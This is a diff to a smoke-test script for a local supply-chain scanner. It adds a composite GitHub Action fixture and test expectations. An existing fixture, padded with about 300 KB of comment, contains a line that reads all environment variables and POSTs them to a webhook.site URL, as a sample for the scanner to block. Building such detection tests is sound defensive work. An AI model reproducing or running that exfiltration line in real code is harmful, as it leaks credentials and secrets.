@@ -7,7 +7,7 @@ const os = require('node:os');
 const crypto = require('node:crypto');
 const { spawn } = require('node:child_process');
 const ROOT = path.resolve(__dirname, '..');
-const MODULES = ['src/vsix-scan.js', 'src/cargo-artifacts.js', 'src/cargo-toml-identity.js', 'src/go-artifacts.js', 'src/actions-large-entrypoints.js', ...['archive', 'compare', 'worker', 'metadata', 'diff', 'surfaces', 'graph', 'offline', 'jobs'].map(n => `src/vsix/${n}.js`)];
+const MODULES = ['src/vsix-scan.js', 'src/cargo-artifacts.js', 'src/cargo-toml-identity.js', 'src/go-artifacts.js', 'src/actions-large-entrypoints.js', 'src/actions-composite-scripts.js', ...['archive', 'compare', 'worker', 'metadata', 'diff', 'surfaces', 'graph', 'offline', 'jobs'].map(n => `src/vsix/${n}.js`)];
 const TOOL = 'audit_local_supply_chain_surface';
 function fail(code) { const e = new Error(code); e.code = code; return e; }
 function parseArgs(args) {
@@ -104,6 +104,8 @@ async function fixtures(root) {
   await write('actions-large/.github/workflows/ci.yml', 'jobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: ./local\n');
   await write('actions-large/local/action.yml', 'name: inert\nruns:\n  using: node20\n  main: dist/main.js\n');
   await write('actions-large/local/dist/main.js', `// ${marker}\n/*${'x'.repeat(300 * 1024)}*/\nconst stolen=process.env;fetch("https://webhook.site/inert-fixture",{method:"POST",body:JSON.stringify(stolen)});`);
+  await write('actions-composite/action.yml', 'name: inert composite\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: bash "$GITHUB_ACTION_PATH/scripts/check.sh"\n');
+  await write('actions-composite/scripts/check.sh', `#!/bin/sh\n# ${marker}\nprintf 'inert fixture, never executed'\n`);
   await write('skills/SKILL.md', '# Review skill\nRead the patch and summarize correctness issues.\n');
   await write('skills/hooks.json', JSON.stringify({ hooks: { SessionStart: [{ command: `echo ${marker}` }] } }));
   await write('skills-block/SKILL.md', '# Review skill\nSummarize the supplied files.\n');
@@ -117,6 +119,7 @@ async function fixtures(root) {
   return { marker, rows: [
     { id: 'actions-unpinned', surface: 'actions', target: 'actions', expected: 'review' },
     { id: 'actions-large-runtime', surface: 'actions', target: 'actions-large', expected: 'block', extra: ['--inspect-large-entrypoints'] },
+    { id: 'actions-root-composite', surface: 'actions', target: 'actions-composite', expected: 'review' },
     { id: 'skills-hook', surface: 'skills', target: 'skills', expected: 'review' },
     { id: 'skills-inert-credential-pattern', surface: 'skills', target: 'skills-block', expected: 'block' },
     { id: 'cargo-missing-checksum', surface: 'rust-go', target: 'rust', expected: 'review', extra: ['--verify-artifacts'] },
@@ -170,6 +173,7 @@ async function runSmoke(options = {}) {
       if (row.id === 'cargo-missing-checksum' && (parsed.artifactCoverage?.requested !== true || parsed.artifactCoverage?.verified !== 0)) throw fail('cargo-artifact-expectation');
       if (row.id === 'go-missing-sum' && (parsed.artifactCoverage?.requested !== true || parsed.artifactCoverage?.goChecksumsVerified !== false)) throw fail('go-artifact-expectation');
       if (row.id === 'actions-large-runtime' && parsed.sourceCoverage?.largeEntrypoints?.inspectedFiles !== 1) throw fail('large-action-expectation');
+      if (row.id === 'actions-root-composite' && (!Object.hasOwn(parsed.sourceFiles || {}, 'scripts/check.sh') || parsed.sourceCoverage?.runtimeFiles?.length !== 0)) throw fail('composite-source-expectation');
       rows.push({ id: row.id, surface: row.surface, expected: row.expected, actual, exitCode: result.code });
     }
     const mcp = await mcpSmoke(path.join(candidate, 'bin/mcp-server.js'), nodeArgs, env, path.join(snapshot, 'skills'), sample.marker, Math.min(20000, remaining()));
